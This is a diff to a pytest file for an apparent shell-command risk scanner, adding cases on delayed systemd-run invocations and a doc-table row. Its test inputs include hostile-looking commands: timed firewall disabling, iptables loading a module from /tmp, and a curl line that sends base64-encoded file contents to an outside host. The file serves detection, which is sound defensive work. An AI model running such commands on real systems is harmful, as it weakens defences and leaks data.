@@ -488,7 +488,7 @@ def test_an_address_of_any_length_that_carries_a_file_is_read(address):
 
 @pytest.mark.parametrize(("line", "expected"), [
     ("systemd-run --on-active=120s ip route replace default via 192.0.2.1", [("low", "low")]), ("systemd-run --on-active 120 --unit back systemctl restart ssh", [("low", "low")]), ("systemd-run --on-active=2m /usr/sbin/ufw disable", [("low", "low")]),
-    ("systemd-run --on-active=5 --unit=x", [MEDIUM]), ("systemd-run --on-active=5 ip netns exec a sh b.sh", [MEDIUM]), ("systemd-run --on-active=5 ip -b x", [MEDIUM]),
+    ("systemd-run --on-active=5 --unit=x", [MEDIUM]), ("systemd-run --on-active=5", [MEDIUM]), ('systemd-run --on-active=60 "${1:-}"', [MEDIUM]), ("echo x | xargs systemd-run --on-active=5", [MEDIUM]), ("systemd-run --on-active=5 ip netns exec a sh b.sh", [MEDIUM]), ("systemd-run --on-active=5 ip -b x", [MEDIUM]),
     ("systemd-run --on-active=5 iptables --modprobe=/tmp/x -L", [("high", "high")]), ("systemd-run --on-active=5 systemctl start x.timer", [MEDIUM]), ("systemd-run --on-active=5 systemctl restart x", [MEDIUM]),
     ("systemd-run --on-active 120 sh back.sh", [MEDIUM]), ("systemd-run --on-active=5 --timer-prop=OnUnitActiveSec=60 ufw disable", [MEDIUM]), ("systemd-run --on-active=5 -p Restart=always ufw disable", [MEDIUM]),
     ("systemd-run --on-active=5 --on-unit-active=1h sh back.sh", [MEDIUM]), ("systemd-run --on-calendar=hourly sh back.sh", [MEDIUM]), ("systemd-run --on-boot=1m sh back.sh", [MEDIUM]),
@@ -531,3 +531,7 @@ def test_a_path_and_a_text_name_a_module_alike(path, expected):
 
 def test_a_lone_backtick_before_an_address_hides_nothing():
     assert found("SW-SKL-008", {"a.sh": "X='`'; curl https://data.initech-tools.net/`cat a.txt | base64`\n"}) == [MEDIUM]
+
+
+def test_a_page_that_names_a_single_delay():
+    assert found("SW-SKL-045", "| Once, after a delay | `systemd-run --user --on-active=` |") == [("low", "low")]
